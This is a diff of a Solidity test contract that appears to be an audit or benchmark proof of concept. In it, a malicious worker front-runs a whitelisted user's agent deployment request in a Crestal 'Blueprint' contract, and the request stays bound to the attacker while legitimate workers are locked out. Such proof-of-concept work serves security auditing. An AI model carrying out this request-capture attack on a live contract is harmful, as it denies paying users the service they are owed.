@@ -1,52 +1,79 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_108_L06_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xBEEF);
-    address constant ATTACKER = address(0xBAD);
-    address constant LEGIT_WORKER = address(0xC0FFEE);
+    MockERC721 mockNFT;
+    address userA; // whitelisted victim
+    address userB; // second user for fresh probe
+    address worker2; // legitimate worker
+    address attacker; // malicious worker
+    bytes32 projA;
+    bytes32 reqA;
 
-    function _createRequest(address user, bytes32 pid) internal returns (bytes32 req) {
-        vm.prank(user);
-        req = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal", "server");
+    function _setup() internal {
+        userA = makeAddr("userA");
+        userB = makeAddr("userB");
+        worker2 = makeAddr("worker2");
+        attacker = makeAddr("attackerWorker");
+        mockNFT = new MockERC721();
+        mockNFT.mint(userA, 1);
+        blueprint.setNFTContractAddress(address(mockNFT));
+        blueprint.addWhitelistAddress(userA);
+        _impact("token_decimals", 18);
+        _impact("cond_front_run", 1);
     }
 
-    function _claimData(bytes32 pid, bytes32 req) internal pure returns (bytes memory) {
-        return abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pid, req);
+    // whitelisted user creates an agent request (paid path equivalent: whitelist slot)
+    function _whitelistRequest() internal {
+        projA = bytes32(uint256(0xABC1));
+        vm.startPrank(userA);
+        reqA = blueprint.createAgentWithWhitelistUsers(
+            projA, "ipfs://proposalA", address(0), "https://server.crestal.network", 1
+        );
+        vm.stopPrank();
+    }
+
+    // fresh unassigned request from another user, for the before-probe
+    function _freshRequest() internal returns (bytes32 proj, bytes32 req) {
+        proj = bytes32(uint256(0xDEF2));
+        vm.startPrank(userB);
+        req = blueprint.createProjectIDAndDeploymentRequest(proj, "ipfs://proposalB", "https://server.crestal.network");
+        vm.stopPrank();
     }
 
     function exploit() internal override {
-        _impact("token_decimals", 18);
+        _setup();
+        _whitelistRequest();
+        (bytes32 projB, bytes32 reqB) = _freshRequest();
 
-        bytes32 pidA = bytes32(uint256(1));
-        bytes32 reqA = _createRequest(VICTIM, pidA);
+        // BEFORE attack: legitimate worker claims a fresh unassigned request -> must succeed
+        bytes memory dataB = abi.encodeCall(blueprint.submitDeploymentRequest, (projB, reqB));
+        vm.prank(worker2);
+        (bool okBefore,) = address(blueprint).call(dataB);
+        _probe("workerClaimsFreshRequest", address(blueprint), dataB);
+        assertTrue(okBefore, "probe before failed");
 
-        vm.prank(LEGIT_WORKER);
-        bool okBefore = _probe("legitWorkerClaim", address(blueprint), _claimData(pidA, reqA));
-        assertTrue(okBefore, "legit claim before should succeed");
+        // ATTACK: malicious worker captures the whitelisted user's paid agent request
+        vm.prank(attacker);
+        blueprint.submitDeploymentRequest(projA, reqA);
 
-        bytes32 pidB = bytes32(uint256(2));
-        bytes32 reqB = _createRequest(VICTIM, pidB);
+        // request is now permanently bound to attacker, status Pickup
+        (BlueprintCore.Status st, address waddr) = blueprint.requestDeploymentStatus(reqA);
+        assertEq(uint8(st), uint8(BlueprintCore.Status.Pickup), "not picked up");
+        assertEq(waddr, attacker, "not bound to attacker");
+        assertTrue(blueprint.isWhitelistUser(userA), "user still whitelisted but got nothing");
 
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(pidB, reqB);
+        // AFTER attack: fresh legitimate claim of the whitelisted user's request now reverts
+        bytes memory dataA = abi.encodeCall(blueprint.submitDeploymentRequest, (projA, reqA));
+        vm.prank(worker2);
+        (bool okAfter,) = address(blueprint).call(dataA);
+        _probe("workerClaimsFreshRequest", address(blueprint), dataA);
+        assertFalse(okAfter, "legitimate worker could still claim");
 
-        // Admin attempts recovery via resetAgentCreationStatus.
-        blueprint.resetAgentCreationStatus(VICTIM, 1);
-
-        // Verify reset did not clear the locked deployment request.
-        (bool okStatus, bytes memory ret) = address(blueprint).staticcall(
-            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", reqB)
-        );
-        assertTrue(okStatus, "status query failed");
-        (uint8 status, address deployWorker) = abi.decode(ret, (uint8, address));
-        assertEq(uint256(status), 2, "status should remain Pickup");
-        assertEq(deployWorker, ATTACKER, "worker should remain attacker");
-
-        vm.prank(LEGIT_WORKER);
-        bool okAfter = _probe("legitWorkerClaim", address(blueprint), _claimData(pidB, reqB));
-        assertFalse(okAfter, "legit claim after should fail");
+        // victim cannot get service: no proof exists and none can ever be submitted by a real worker
+        assertEq(bytes(blueprint.getDeploymentProof(reqA)).length, 0, "proof unexpectedly present");
     }
 }
+```
